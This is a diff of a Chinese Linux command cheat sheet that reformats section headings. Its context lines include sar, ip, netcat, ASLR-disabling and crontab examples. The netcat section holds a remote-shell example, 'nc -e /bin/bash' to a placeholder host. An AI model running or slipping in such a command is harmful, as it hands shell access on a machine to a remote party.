@@ -49,7 +49,7 @@ common operations and commands
     _删除120分钟之前修改过的文件_
     find ./ -mmin +120 -type f | xargs rm -rf
     ```
-* **Linux/UNIX性能统计工具Sar(Sysstat)**：
+### Linux/UNIX性能统计工具Sar(Sysstat)：
     ```
     查看CPU使用率（每隔1s打印一次）
     sar -u ALL 1
@@ -62,7 +62,7 @@ common operations and commands
 
     查看network使用率（负载）
     sar -n DEV 1
-* **ip/route命令**：
+### ip/route命令：
     ```
     查询路由
     # route
@@ -98,7 +98,7 @@ common operations and commands
     ip netns add net0
     ip netns exec net0 bash
     ```
-* **Netcat(nc)命令**：
+### Netcat(nc)命令：
     ```
     1、Creating a shell
        Remote machine:
@@ -112,34 +112,34 @@ common operations and commands
        Remote machine:
          nc -e /bin/bash local_machine 8088
     ```
-* **循环执行shell命令**：
+### 循环执行shell命令：
     
     **while : ;do \<command\>; done;**
     ```
     每隔1s查询一下process_name进程，直到输入Ctrl+c才停止
     while : ; do ps -ef|grep process_name|grep -v grep; sleep 1; done;
     ```
-* **生成全二进制1的文件**：
+### 生成全二进制1的文件：
 
     **dd if=/dev/zero bs=1 count=1024 | tr "\000" "\377" > foo**
     ```
     利用dd命令生成全0的1k数据，然后用tr替换功能成全1的FF数据，写入文件
     ```
-* **跟踪可执行ELF文件程序的系统调用**：
+### 跟踪可执行ELF文件程序的系统调用：
 
     **ltrace /usr/bin/id**  
     ```
     strace - trace system calls and signals  
     ltrace - A library call tracer
     ```
-* **关闭ASLR的方法**：
+### 关闭ASLR的方法：
 
     **setarch x86_64 -R program_bin**  
     ```
     在x86_64架构下，利用setarch工具关闭program_bin的地址随机功能  
     Linux supports different execution domains (aka personalities ) for each process.
     ```
-* **进程树pstree的用法**：
+### 进程树pstree的用法：
 
     **pstree -npu -al 2244**  
     ```
@@ -158,7 +158,7 @@ common operations and commands
            |           `-sshd(2342)---sshd(2349,scz)---bash(2350)
            ...
     ```
-* **chattr和lsattr的用法**：
+### chattr和lsattr的用法：
 
     [Linux chattr and lsattr commands](https://www.computerhope.com/unix/chattr.htm)
 
@@ -172,19 +172,19 @@ common operations and commands
     ```
     sudo chattr +a appendonly && lsattr appendonly
     ```
-* **tree的用法：打印树状目录结构**：
+### tree的用法：打印树状目录结构：
 
     **tree -apgu --dirsfirst**  
     ```
     .
     ├── [drwx------ root     root    ]  .ssh
-    │   ├── [-rw------- root     root    ]  authorized_keys
-    │   └── [-rw-r--r-- root     root    ]  known_hosts
+    │   ├── [-rw------- root     root    ]  authorized_keys
+    │   └── [-rw-r--r-- root     root    ]  known_hosts
     ├── [-rw------- root     root    ]  .history
     ├── [-rw------- root     root    ]  .lesshst
     ├── [-rw------- root     root    ]  .vimrc
     ```
-* **crontab的用法**：
+### crontab的用法：
 
     **查询指定用户的定时任务**  
     ```    
